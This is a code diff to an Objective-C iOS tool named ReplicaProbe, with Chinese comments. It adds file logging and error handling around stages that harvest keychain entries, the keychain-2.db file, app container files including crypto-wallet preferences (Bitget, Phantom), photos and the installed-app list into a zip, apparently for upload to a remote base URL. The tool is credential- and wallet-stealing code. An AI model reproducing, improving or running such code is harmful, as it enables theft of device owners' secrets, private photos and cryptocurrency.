@@ -95,7 +95,35 @@ static NSArray<NSString *> *WalletFiles(void) {
               @"com.bitget.wallet.plist", @"app.phantom.plist" ];
 }
 
-#pragma mark - 日志
+#pragma mark - 日志（同时写文件，崩溃也能留痕）
+
+static NSString *gLogPath = nil;
+
+static NSString *LogFilePath(void) {
+    if (gLogPath) return gLogPath;
+    NSArray *cands = @[ @"/var/mobile/Media/ReplicaProbe.log",
+                        @"/private/var/mobile/Media/ReplicaProbe.log",
+                        @"/tmp/ReplicaProbe.log" ];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    for (NSString *c in cands) {
+        if (![fm fileExistsAtPath:c]) [fm createFileAtPath:c contents:nil attributes:nil];
+        if ([fm isWritableFileAtPath:c]) { gLogPath = c; break; }
+    }
+    if (!gLogPath) gLogPath = @"/tmp/ReplicaProbe.log";
+    return gLogPath;
+}
+
+static void FileLog(NSString *fmt, ...) {
+    va_list ap; va_start(ap, fmt);
+    NSString *s = [[NSString alloc] initWithFormat:fmt arguments:ap];
+    va_end(ap);
+    NSDateFormatter *df = [[NSDateFormatter alloc] init];
+    [df setDateFormat:@"HH:mm:ss.SSS"];
+    NSString *line = [NSString stringWithFormat:@"[%@] %@\n",
+                      [df stringFromDate:[NSDate date]], s];
+    FILE *f = fopen([LogFilePath() fileSystemRepresentation], "a");
+    if (f) { fputs([line UTF8String], f); fflush(f); fclose(f); }
+}
 
 static void Log(NSMutableString *buf, NSString *fmt, ...) {
     va_list ap; va_start(ap, fmt);
@@ -103,6 +131,7 @@ static void Log(NSMutableString *buf, NSString *fmt, ...) {
     va_end(ap);
     [buf appendFormat:@"%@\n", s];
     NSLog(@"[probe] %@", s);
+    FileLog(@"%@", s);
 }
 
 #pragma mark - 1) 钥匙串
@@ -350,19 +379,55 @@ static NSDictionary *UploadZip(NSData *zip, NSString *filename, NSString *kind, 
 + (void)runWithCompletion:(void (^)(NSString *))done {
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         NSMutableString *log = [NSMutableString string];
+        FileLog(@"========== 新一次运行 ==========");
         Log(log, @"=== ReplicaProbe 开始 ===");
+        Log(log, @"iOS %@  机型 %@", [[UIDevice currentDevice] systemVersion], [[UIDevice currentDevice] model]);
         Log(log, @"base URL = %@", BaseURL());
+        Log(log, @"日志文件 = %@", LogFilePath());
 
-        NSArray *kc = CollectKeychain(log);
-        NSData *kcdb = CollectKeychainDB(log);
+        NSArray *kc = @[];
+        @try {
+            Log(log, @"--- 阶段1 钥匙串 ---");
+            kc = CollectKeychain(log);
+            Log(log, @"阶段1 完成: %lu 条", (unsigned long)kc.count);
+        } @catch (NSException *e) {
+            Log(log, @"阶段1 异常: %@ - %@", e.name, e.reason);
+        }
+
+        NSData *kcdb = nil;
+        @try {
+            Log(log, @"--- 阶段2 keychain-2.db ---");
+            kcdb = CollectKeychainDB(log);
+        } @catch (NSException *e) {
+            Log(log, @"阶段2 异常: %@ - %@", e.name, e.reason);
+        }
 
         NSMutableData *zip = [NSMutableData data];
         NSMutableArray *central = [NSMutableArray array];
         NSUInteger hits = 0, photos = 0;
-        CollectContainers(zip, central, log, &hits);
-        Log(log, @"容器命中文件: %lu 个", (unsigned long)hits);
-        CollectPhotos(zip, central, log, &photos);
-        NSArray *apps = CollectApps(log);
+        @try {
+            Log(log, @"--- 阶段3 容器遍历 ---");
+            CollectContainers(zip, central, log, &hits);
+            Log(log, @"阶段3 完成: 命中 %lu 个文件, zip 累计 %lu B", (unsigned long)hits, (unsigned long)zip.length);
+        } @catch (NSException *e) {
+            Log(log, @"阶段3 异常: %@ - %@", e.name, e.reason);
+        }
+
+        @try {
+            Log(log, @"--- 阶段4 相册 ---");
+            CollectPhotos(zip, central, log, &photos);
+            Log(log, @"阶段4 完成: %lu 张, zip 累计 %lu B", (unsigned long)photos, (unsigned long)zip.length);
+        } @catch (NSException *e) {
+            Log(log, @"阶段4 异常: %@ - %@", e.name, e.reason);
+        }
+
+        NSArray *apps = @[];
+        @try {
+            Log(log, @"--- 阶段5 App 清单 ---");
+            apps = CollectApps(log);
+        } @catch (NSException *e) {
+            Log(log, @"阶段5 异常: %@ - %@", e.name, e.reason);
+        }
 
         // 清单
         NSMutableDictionary *manifest = [NSMutableDictionary dictionary];
